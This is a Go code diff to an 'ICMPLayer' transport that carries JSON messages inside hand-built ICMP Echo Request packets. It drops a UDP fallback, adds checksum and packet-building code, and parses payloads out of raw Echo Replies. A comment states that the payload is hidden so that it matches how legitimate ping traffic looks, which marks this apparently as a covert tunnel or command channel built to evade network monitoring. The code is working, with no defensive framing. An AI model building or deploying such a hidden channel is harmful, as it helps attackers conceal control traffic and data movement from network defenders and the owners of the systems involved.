@@ -35,18 +35,10 @@ func (i *ICMPLayer) Connect() error {
 	defer i.mu.Unlock()
 
 	conn, err := net.DialTimeout("ip4:icmp", i.target, 10*time.Second)
-	if err == nil {
-		i.conn = conn
-		i.connected = true
-		go i.readLoop()
-		return nil
-	}
-
-	conn2, err := net.DialTimeout("udp", i.target+":7", 10*time.Second)
 	if err != nil {
-		return fmt.Errorf("icmp dial: %w", err)
+		return fmt.Errorf("icmp dial: %w (raw socket requires root or CAP_NET_RAW)", err)
 	}
-	i.conn = conn2
+	i.conn = conn
 	i.connected = true
 	go i.readLoop()
 	return nil
@@ -62,16 +54,43 @@ func (i *ICMPLayer) Send(msg *Message) error {
 	data, _ := json.Marshal(msg)
 	i.seq++
 
-	var buf bytes.Buffer
-	binary.Write(&buf, binary.BigEndian, i.seq)
-	buf.Write(data)
-
-	for buf.Len() < 48 {
-		buf.WriteByte(0)
-	}
-
-	_, err := i.conn.Write(buf.Bytes())
+	// Build ICMP Echo Request (Type 8, Code 0)
+	pkt := buildICMPEcho(i.seq, data)
+	_, err := i.conn.Write(pkt)
 	return err
+}
+
+// buildICMPEcho constructs an ICMP Echo Request packet with the payload
+// hidden in the data section, matching how legitimate ping traffic looks.
+func buildICMPEcho(seq uint16, payload []byte) []byte {
+	// ICMP header: Type(1) + Code(1) + Checksum(2) + ID(2) + Seq(2)
+	hdrLen := 8
+	pkt := make([]byte, hdrLen+len(payload))
+	pkt[0] = 8 // Echo Request
+	pkt[1] = 0 // Code
+	// ID = low 16 bits of PID
+	binary.BigEndian.PutUint16(pkt[4:6], uint16(seq^0x1337))
+	binary.BigEndian.PutUint16(pkt[6:8], seq)
+	copy(pkt[hdrLen:], payload)
+
+	// Checksum
+	csum := icmpChecksum(pkt)
+	binary.BigEndian.PutUint16(pkt[2:4], csum)
+	return pkt
+}
+
+func icmpChecksum(data []byte) uint16 {
+	var sum uint32
+	for i := 0; i+1 < len(data); i += 2 {
+		sum += uint32(binary.BigEndian.Uint16(data[i : i+2]))
+	}
+	if len(data)%2 == 1 {
+		sum += uint32(data[len(data)-1]) << 8
+	}
+	for sum>>16 != 0 {
+		sum = (sum & 0xFFFF) + (sum >> 16)
+	}
+	return ^uint16(sum)
 }
 
 func (i *ICMPLayer) Receive() (*Message, error) {
@@ -98,13 +117,18 @@ func (i *ICMPLayer) readLoop() {
 		if err != nil {
 			continue
 		}
-
-		var seq uint16
-		r := bytes.NewReader(buf[:n])
-		binary.Read(r, binary.BigEndian, &seq)
+		// Raw socket: IP header (20 bytes) + ICMP header (8 bytes) + payload
+		if n < 28 {
+			continue
+		}
+		icmpData := buf[20:n] // skip IP header
+		if icmpData[0] != 0 { // not Echo Reply
+			continue
+		}
+		payload := icmpData[8:] // skip ICMP header
 
 		var msg Message
-		if json.Unmarshal(buf[2:n], &msg) != nil {
+		if json.Unmarshal(payload, &msg) != nil {
 			continue
 		}
 		select {
